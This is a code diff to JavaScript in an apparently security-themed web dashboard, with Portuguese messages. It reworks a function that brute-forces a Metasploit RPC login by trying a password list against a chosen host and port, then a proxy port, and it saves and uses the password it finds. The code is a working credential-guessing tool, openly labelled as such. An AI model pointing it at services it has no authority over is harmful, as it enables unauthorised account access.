@@ -2215,7 +2215,7 @@ button:hover,.btn:hover,.action-btn:hover{
           _msfBruteRunning=true;
           var user=document.getElementById('msf-rpc-user').value||'msf';
           var host=document.getElementById('msf-rpc-host').value||'localhost';
-          var port=document.getElementById('msf-rpc-port').value||'55553';
+          var port=parseInt(document.getElementById('msf-rpc-port').value||'55553');
           var custom=document.getElementById('msf-brute-custom').value.trim();
           var list=custom?custom.split(',').map(function(s){return s.trim();}).filter(Boolean):MSF_BRUTE_LIST;
           var spd=parseInt(document.getElementById('msf-brute-speed').value)||2;
@@ -2223,11 +2223,35 @@ button:hover,.btn:hover,.action-btn:hover{
           var o=document.getElementById('msf-out');
           var bs=document.getElementById('msf-brute-status');
           var i=0;
-          var proxyPort=parseInt(port)+1;
-          var url='http://'+host+':'+proxyPort;
+          var directUrl='http://'+host+':'+port;
+          var proxyUrl='http://'+host+':'+(port+1);
           document.getElementById('msf-brute-go').style.display='none';
           document.getElementById('msf-brute-stop').style.display='';
-          if(o)o.innerHTML+='<span style="color:#ffb86c">[*] BRUTE FORCE: '+user+'@'+host+':'+proxyPort+'  ('+list.length+' senhas)\n</span>';
+          if(o)o.innerHTML+='<span style="color:#ffb86c">[*] BRUTE FORCE: '+user+'@'+host+':'+port+'  ('+list.length+' senhas)\n</span>';
+
+          function onFound(pass, url){
+            _msfBruteRunning=false;
+            document.getElementById('msf-brute-go').style.display='';
+            document.getElementById('msf-brute-stop').style.display='none';
+            document.getElementById('msf-rpc-pass').value=pass;
+            localStorage.setItem('msfPass',pass);
+            if(bs)bs.textContent='\u2713 SENHA: '+pass;
+            if(o)o.innerHTML+='<span style="color:#50fa7b">[+] SENHA ENCONTRADA: '+pass+'\n</span>';
+            _MSF_RPC.connect(url,user,pass,function(){});
+            var s=document.getElementById('msf-rpc-status');if(s){s.textContent='REAL KALI';s.style.color='#50fa7b';s.style.borderColor='#50fa7b';}
+          }
+
+          function tryUrl(url, pass, onOk, onFail){
+            var ctrl=typeof AbortController!=='undefined'?new AbortController():null;
+            var timer=ctrl?setTimeout(function(){ctrl.abort();onFail();},1800):null;
+            fetch(url+'/api/1.0',{method:'POST',headers:{'Content-Type':'application/json'},
+              body:JSON.stringify(['auth.login',user,pass]),
+              signal:ctrl?ctrl.signal:undefined})
+              .then(function(r){clearTimeout(timer);return r.json();})
+              .then(function(d){if(d&&d.token){onOk();}else{onFail();}})
+              .catch(function(){clearTimeout(timer);onFail();});
+          }
+
           function tryPass(){
             if(!_msfBruteRunning){return;}
             if(i>=list.length){
@@ -2235,30 +2259,22 @@ button:hover,.btn:hover,.action-btn:hover{
               document.getElementById('msf-brute-go').style.display='';
               document.getElementById('msf-brute-stop').style.display='none';
               if(bs)bs.textContent='Sem sucesso';
-              if(o)o.innerHTML+='<span style="color:#ff5555">[-] Brute force encerrado — senha não encontrada\n</span>';
+              if(o)o.innerHTML+='<span style="color:#ff5555">[-] Brute force encerrado — senha não na lista\n</span><span style="color:#ffb86c">[!] Adicione a senha no campo acima e tente novamente\n</span>';
               return;
             }
             var pass=list[i++];
             if(bs)bs.textContent='['+(i)+'/'+list.length+'] '+pass;
-            var ctrl=typeof AbortController!=='undefined'?new AbortController():null;
-            var timer=ctrl?setTimeout(function(){ctrl.abort();tryPass();},1800):null;
-            fetch(url+'/api/1.0',{method:'POST',headers:{'Content-Type':'application/json'},body:'["auth.login","'+user+'","'+pass+'"]',signal:ctrl?ctrl.signal:undefined})
-              .then(function(r){return r.json();})
-              .then(function(d){
-                clearTimeout(timer);
-                if(d&&d.token){
-                  _msfBruteRunning=false;
-                  document.getElementById('msf-brute-go').style.display='';
-                  document.getElementById('msf-brute-stop').style.display='none';
-                  document.getElementById('msf-rpc-pass').value=pass;
-                  localStorage.setItem('msfPass',pass);
-                  if(bs)bs.textContent='✓ SENHA: '+pass;
-                  if(o)o.innerHTML+='<span style="color:#50fa7b">[+] SENHA ENCONTRADA: '+pass+'\n</span>';
-                  _MSF_RPC.connect(url,user,pass,function(){});
-                  var s=document.getElementById('msf-rpc-status');if(s){s.textContent='REAL KALI';s.style.color='#50fa7b';}
-                } else {_msfBruteInterval=setTimeout(tryPass,delay);}
-              })
-              .catch(function(){clearTimeout(timer);_msfBruteInterval=setTimeout(tryPass,delay/2);});
+            // try direct port first, then proxy port
+            tryUrl(directUrl, pass,
+              function(){ onFound(pass, directUrl); },
+              function(){
+                if(!_msfBruteRunning)return;
+                tryUrl(proxyUrl, pass,
+                  function(){ onFound(pass, proxyUrl); },
+                  function(){ if(_msfBruteRunning)_msfBruteInterval=setTimeout(tryPass,delay); }
+                );
+              }
+            );
           }
           tryPass();
         };
